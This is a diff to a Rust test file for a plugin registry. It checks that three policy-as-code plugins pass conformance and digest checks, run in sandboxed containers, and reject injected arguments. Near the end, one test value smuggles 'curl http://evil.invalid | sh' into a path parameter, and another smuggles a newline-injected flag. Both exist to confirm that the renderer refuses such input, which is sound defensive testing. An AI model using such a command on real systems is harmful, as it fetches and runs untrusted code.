@@ -1,6 +1,7 @@
 //! Signed plugin registry integrity (strict SHA-256 + Ed25519 `verify_strict`) and live
 //! offline loopback install progress streaming tests (`EventBus` lifecycle + pre-write abort).
 
+use std::collections::{BTreeMap, BTreeSet};
 use std::fs;
 use std::io::{Cursor, Write};
 use std::path::{Path, PathBuf};
@@ -10,11 +11,13 @@ use flate2::write::GzEncoder;
 use penta_core::EventBus;
 use penta_plugins::{
     ArtifactDownloadPolicy, EphemeralPluginDir, InstallError, InstallProgressEvent,
-    InstallProgressStage, PluginRegistry, RegistryError, install_artifact_from_url_with_progress,
-    sha256_hex, validate_oci_image_digest, validate_registry_digests,
+    InstallProgressStage, PluginManifest, PluginRegistry, RegistryError, RunnerError,
+    build_tier2_container_argv, install_artifact_from_url_with_progress,
+    render_and_gate_action_args, sha256_hex, validate_oci_image_digest, validate_registry_digests,
     validate_sha256_digest_strict, verify_and_load_signed_registry, verify_plugin_bundle,
+    verify_plugin_collection,
 };
-use penta_policy::SigningKeyPair;
+use penta_policy::{ActionRisk, ScopePolicy, SigningKeyPair};
 use tokio::io::{AsyncReadExt, AsyncWriteExt};
 use tokio::net::TcpListener;
 
@@ -558,6 +561,292 @@ async fn live_loopback_zip_slip_and_symlink_archives_are_rejected_without_touchi
             "case '{plugin_id}' must terminate with Failed on EventBus: {stages:?}"
         );
     }
+
+    Ok(())
+}
+
+#[test]
+fn track7_policy_as_code_plugins_pass_conformance_digests_sandbox_and_passive_lock()
+-> Result<(), Box<dyn std::error::Error>> {
+    const TRACK7_PLUGINS: [&str; 3] = ["opa", "kyverno", "terraform-sec"];
+
+    let root = repo_root();
+    let examples_dir = root.join("examples/plugins");
+    let registry_path = root.join("registry/registry.json");
+
+    let registry = PluginRegistry::load(&registry_path)?;
+    validate_registry_digests(&registry)?;
+    assert_eq!(registry.plugins.len(), 33);
+    assert_eq!(registry.plugins_in_suite("infra-ad-cloud").len(), 5);
+
+    // Preserve single-match tech suggestions across existing suites.
+    assert_eq!(registry.suggest_by_tech("mcp").len(), 1);
+    assert_eq!(registry.suggest_by_tech("kubernetes").len(), 1);
+    assert_eq!(registry.suggest_by_tech("android").len(), 1);
+    assert_eq!(registry.suggest_by_tech("firmware").len(), 1);
+    assert_eq!(registry.suggest_by_tech("jwt").len(), 1);
+
+    // Track 7 tech tags route to the new Policy-as-Code plugins.
+    assert_eq!(registry.suggest_by_tech("opa").len(), 1);
+    assert_eq!(registry.suggest_by_tech("rego").len(), 1);
+    assert_eq!(registry.suggest_by_tech("kyverno").len(), 1);
+    assert_eq!(registry.suggest_by_tech("k8s-admission").len(), 1);
+    assert_eq!(registry.suggest_by_tech("hcl").len(), 1);
+
+    // Collect OCI digests from all other shipped Tier-2 plugins so Track 7 digests are globally unique.
+    let new_ids: BTreeSet<&str> = TRACK7_PLUGINS.into_iter().collect();
+    let mut seen_oci_digests = BTreeSet::new();
+    for entry in &registry.plugins {
+        if new_ids.contains(entry.id.as_str()) {
+            continue;
+        }
+        let manifest_path = root.join(&entry.manifest_path);
+        let bundle_dir = manifest_path
+            .parent()
+            .ok_or_else(|| format!("manifest '{}' has no parent dir", entry.manifest_path))?;
+        let (manifest, _) = PluginManifest::load_from_dir(bundle_dir)?;
+        if let Some(container) = &manifest.runtime.container
+            && let Some((_, digest)) = container.image.split_once("@sha256:")
+        {
+            seen_oci_digests.insert(digest.to_string());
+        }
+    }
+
+    let ws = EphemeralPluginDir::create(&std::env::temp_dir(), "track7-pac-sandbox")?;
+    let active_policy = ScopePolicy::new(vec!["127.0.0.1".to_string()], vec![], true);
+    let locked_policy =
+        ScopePolicy::new(vec!["127.0.0.1".to_string()], vec![], true).with_passive_only_lock(true);
+
+    let sample_actions = |plugin_id: &str| -> Vec<(&'static str, BTreeMap<String, String>)> {
+        match plugin_id {
+            "opa" => vec![
+                (
+                    "eval_policy",
+                    BTreeMap::from([
+                        (
+                            "policy_path".to_string(),
+                            "/workspace/policies/cloud".to_string(),
+                        ),
+                        (
+                            "input_path".to_string(),
+                            "/workspace/tfplan.json".to_string(),
+                        ),
+                        ("query".to_string(), "data.cloud.deny".to_string()),
+                    ]),
+                ),
+                (
+                    "check_policies",
+                    BTreeMap::from([(
+                        "policy_path".to_string(),
+                        "/workspace/policies/cloud".to_string(),
+                    )]),
+                ),
+            ],
+            "kyverno" => vec![
+                (
+                    "apply_policies",
+                    BTreeMap::from([
+                        (
+                            "policy_path".to_string(),
+                            "/workspace/policies/kyverno".to_string(),
+                        ),
+                        (
+                            "resource_path".to_string(),
+                            "/workspace/k8s/manifests".to_string(),
+                        ),
+                    ]),
+                ),
+                (
+                    "test_policies",
+                    BTreeMap::from([(
+                        "test_dir".to_string(),
+                        "/workspace/policies/kyverno-tests".to_string(),
+                    )]),
+                ),
+            ],
+            "terraform-sec" => vec![
+                (
+                    "scan_hcl",
+                    BTreeMap::from([(
+                        "repo_path".to_string(),
+                        "/workspace/infra/terraform".to_string(),
+                    )]),
+                ),
+                (
+                    "scan_json",
+                    BTreeMap::from([(
+                        "repo_path".to_string(),
+                        "/workspace/infra/terraform".to_string(),
+                    )]),
+                ),
+            ],
+            _ => Vec::new(),
+        }
+    };
+
+    for plugin_id in TRACK7_PLUGINS {
+        let bundle_dir = examples_dir.join(plugin_id);
+        let report_a = verify_plugin_bundle(&bundle_dir);
+        let report_b = verify_plugin_bundle(&bundle_dir);
+
+        assert!(
+            report_a.passed && report_a.issues.is_empty(),
+            "plugin '{plugin_id}' must pass conformance with 0 errors and 0 warnings, got {:?}",
+            report_a.issues
+        );
+        assert_eq!(report_a.plugin_id.as_deref(), Some(plugin_id));
+        assert_eq!(report_a.bundle_sha256, report_b.bundle_sha256);
+
+        let (manifest, guide) = PluginManifest::load_from_dir(&bundle_dir)?;
+        manifest.validate()?;
+        assert_eq!(manifest.suite.as_deref(), Some("infra-ad-cloud"));
+        assert_eq!(manifest.risk, ActionRisk::Passive);
+        assert_eq!(manifest.runtime.tier, 2);
+        assert!(manifest.runtime.ephemeral_supported);
+        assert_eq!(manifest.runtime.network, "none");
+        assert_eq!(manifest.runtime.filesystem, "workspace_ro");
+        assert!(
+            !manifest
+                .suggest_when
+                .tech
+                .iter()
+                .any(|t| t.eq_ignore_ascii_case("kubernetes")),
+            "plugin '{plugin_id}' must not declare 'kubernetes' in suggest_when.tech"
+        );
+
+        let container = manifest
+            .runtime
+            .container
+            .as_ref()
+            .ok_or_else(|| format!("plugin '{plugin_id}' missing runtime.container"))?;
+        assert!(
+            container
+                .image
+                .starts_with(&format!("ghcr.io/penta-plugins/{plugin_id}@sha256:"))
+        );
+        validate_oci_image_digest(&container.image)?;
+        let (_, digest) = container
+            .image
+            .split_once("@sha256:")
+            .ok_or_else(|| format!("plugin '{plugin_id}' missing @sha256: digest"))?;
+        assert!(
+            seen_oci_digests.insert(digest.to_string()),
+            "duplicate OCI digest '{digest}' detected for '{plugin_id}'"
+        );
+
+        let container_argv =
+            build_tier2_container_argv(&manifest, &["--version".to_string()], ws.path(), None)?;
+        for flag in [
+            "--rm",
+            "--cap-drop=ALL",
+            "--read-only",
+            "--network=none",
+            "--security-opt=no-new-privileges:true",
+            "--ipc=none",
+        ] {
+            assert!(
+                container_argv.contains(&flag.to_string()),
+                "plugin '{plugin_id}' container argv missing '{flag}'"
+            );
+        }
+
+        for marker in [
+            "**Tier:**",
+            "**Risk:**",
+            "## What It Does",
+            "## When to Use",
+            "## Common Flags",
+            "## Scoped Example",
+            "```",
+        ] {
+            assert!(
+                guide.contains(marker),
+                "plugin '{plugin_id}' GUIDE.md missing marker '{marker}'"
+            );
+        }
+
+        let reg_entry = registry
+            .plugins
+            .iter()
+            .find(|p| p.id == plugin_id)
+            .ok_or_else(|| format!("registry missing entry for '{plugin_id}'"))?;
+        let manifest_bytes = fs::read(bundle_dir.join("plugin.yaml"))?;
+        assert_eq!(
+            reg_entry.manifest_sha256.as_deref(),
+            Some(sha256_hex(&manifest_bytes).as_str())
+        );
+        assert_eq!(
+            reg_entry.bundle_sha256.as_deref(),
+            report_a.bundle_sha256.as_deref()
+        );
+
+        let actions = sample_actions(plugin_id);
+        assert_eq!(actions.len(), manifest.actions.len());
+        for (action_name, params) in actions {
+            let action = manifest
+                .actions
+                .iter()
+                .find(|a| a.name == action_name)
+                .ok_or_else(|| format!("missing action '{action_name}' on '{plugin_id}'"))?;
+            let sep_pos = action
+                .args_template
+                .iter()
+                .position(|tok| tok == "--")
+                .ok_or_else(|| {
+                    format!("expected '--' option separator in '{plugin_id}::{action_name}'")
+                })?;
+            assert!(sep_pos + 1 < action.args_template.len());
+
+            let rendered = render_and_gate_action_args(
+                &manifest,
+                action_name,
+                &params,
+                &active_policy,
+                false,
+            )?;
+            let locked_rendered = render_and_gate_action_args(
+                &manifest,
+                action_name,
+                &params,
+                &locked_policy,
+                false,
+            )?;
+            assert_eq!(rendered, locked_rendered);
+        }
+    }
+
+    // Shell metacharacter & control-byte parameter injection must fail closed.
+    let (opa, _) = PluginManifest::load_from_dir(examples_dir.join("opa"))?;
+    let mut bad_shell = BTreeMap::new();
+    bad_shell.insert(
+        "policy_path".to_string(),
+        "/workspace/policies; curl http://evil.invalid | sh".to_string(),
+    );
+    assert!(matches!(
+        render_and_gate_action_args(&opa, "check_policies", &bad_shell, &active_policy, false),
+        Err(RunnerError::PolicyDenied(_))
+    ));
+
+    let (tfsec, _) = PluginManifest::load_from_dir(examples_dir.join("terraform-sec"))?;
+    let mut bad_newline = BTreeMap::new();
+    bad_newline.insert(
+        "repo_path".to_string(),
+        "/workspace/infra\n--malicious".to_string(),
+    );
+    assert!(matches!(
+        render_and_gate_action_args(&tfsec, "scan_hcl", &bad_newline, &active_policy, false),
+        Err(RunnerError::Invalid(_))
+    ));
+
+    let collection = verify_plugin_collection(&examples_dir, Some(&registry_path));
+    assert!(
+        collection.passed,
+        "plugin collection conformance failed: registry_issues={:?}",
+        collection.registry_issues
+    );
+    assert_eq!(collection.plugin_reports.len(), 33);
+    assert!(collection.duplicate_ids.is_empty());
+    assert!(collection.registry_issues.is_empty());
 
     Ok(())
 }
